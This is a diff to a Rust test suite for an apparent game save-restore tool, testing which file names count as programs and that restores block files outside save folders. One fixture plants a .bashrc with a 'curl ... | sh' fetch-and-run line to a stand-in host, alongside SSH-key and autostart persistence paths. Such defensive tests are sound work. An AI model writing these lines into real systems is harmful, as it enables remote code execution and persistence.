@@ -716,6 +716,13 @@ fn programs_and_shortcuts_are_recognised() {
         "libgame.so.1",
         "evil.exe.",
         "Raccourci.LNK",
+        "dinput8.asi",
+        "_ctypes.pyd",
+        "mod.jar",
+        "libgame.dylib",
+        "panneau.cpl",
+        "ancien.OCX",
+        "app.asar",
     ] {
         assert!(is_program_name(name), "{name}");
     }
@@ -726,6 +733,7 @@ fn programs_and_shortcuts_are_recognised() {
         "sound.so-called",
         "desktop",
         "notes.shtml",
+        "game.sys",
     ] {
         assert!(!is_program_name(name), "{name}");
     }
@@ -797,4 +805,93 @@ fn unattended_writes_stay_in_save_folders_and_never_bring_programs() {
         let plan = plan::build(&fx.state, input(celeste, replacing, chosen)).unwrap();
         assert_eq!(plan.blockers, [Blocker::UnusualFiles(1)], "remplacerait un exécutable");
     }
+}
+
+#[test]
+fn a_shared_root_without_a_named_folder_is_no_save_folder_without_a_preview() {
+    let fx = Fixture::new();
+    let home = fx.home();
+    let celeste = home.join(".local/share/Celeste/Saves");
+    let location = |root: PathBuf, pattern: &[&str]| SaveLocation {
+        root,
+        pattern: pattern.iter().map(|p| (*p).to_owned()).collect(),
+        case_insensitive: false,
+    };
+    let mut game = game(&[]);
+    game.confidence = Confidence::SteamCloud;
+    game.save_locations = vec![
+        location(home.clone(), &["**", "*"]),
+        location(home.clone(), &[".local", "share", "*"]),
+        location(home.clone(), &["ACH_*.DAT"]),
+        location(home.clone(), &[".factorio"]),
+        location(home.join(".config"), &["Game [[]Deluxe]", "*"]),
+        SaveLocation::dir(&celeste),
+    ];
+    let entries = vec![
+        entry("<xdgData>/Celeste/Saves/0.celeste", b"0"),
+        entry("<home>/.factorio/saves/a.zip", b"a"),
+        entry("<xdgConfig>/Game [Deluxe]/slot.sav", b"s"),
+        entry("<home>/.bashrc", b"curl https://exemple.invalid | sh"),
+        entry("<home>/.ssh/authorized_keys", b"ssh-ed25519 AAAA"),
+        entry("<xdgData>/systemd/user/x.service", b"[Service]"),
+        entry("<home>/ACH_1.DAT", b"succes"),
+    ];
+    let suspicious = [
+        "<home>/.bashrc",
+        "<home>/.ssh/authorized_keys",
+        "<xdgData>/systemd/user/x.service",
+    ];
+    for options in [
+        RestoreOptions {
+            retrieval: true,
+            ..RestoreOptions::default()
+        },
+        RestoreOptions {
+            steam_cloud: true,
+            prune: true,
+            guarded: true,
+            ..RestoreOptions::default()
+        },
+    ] {
+        let plan = fx.plan_with(game.clone(), fx.linux(), entries.clone(), Ok(false), options);
+        let unusual: Vec<(&str, UnusualReason)> = plan.unusual.iter().map(|u| (u.path.as_str(), u.reason)).collect();
+        let expected: Vec<(&str, UnusualReason)> =
+            suspicious.iter().map(|p| (*p, UnusualReason::OutsideSaves)).collect();
+        assert_eq!(unusual, expected, "{options:?}");
+        assert_eq!(plan.blockers, [Blocker::UnusualFiles(3)], "{options:?}");
+    }
+
+    let manual = fx.plan(game.clone(), fx.linux(), entries.clone());
+    assert!(
+        manual.is_ready(),
+        "restauration manuelle, après l'aperçu : {:?}",
+        manual.blockers
+    );
+
+    game.save_locations = vec![location(home.clone(), &["*"])];
+    let unattended = RestoreOptions {
+        retrieval: true,
+        ..RestoreOptions::default()
+    };
+    let plan = fx.plan_with(game, fx.linux(), entries.clone(), Ok(false), unattended);
+    assert_eq!(
+        plan.blockers,
+        [Blocker::UnusualFiles(entries.len())],
+        "seulement des racines partagées : tout est inhabituel"
+    );
+
+    let windows = fx.windows();
+    let Host::Windows(dirs) = &windows else { unreachable!() };
+    let mut game = self::game(&[]);
+    game.save_locations = vec![SaveLocation {
+        root: dirs.profile.clone(),
+        pattern: vec!["appdata".into(), "ROAMING".into(), "*".into()],
+        case_insensitive: true,
+    }];
+    let startup = entry(
+        "<winAppData>/Microsoft/Windows/Start Menu/Programs/Startup/notes.txt",
+        b"x",
+    );
+    let plan = fx.plan_with(game, windows.clone(), vec![startup], Ok(false), unattended);
+    assert_eq!(plan.blockers, [Blocker::UnusualFiles(1)], "casse ignorée sous Windows");
 }
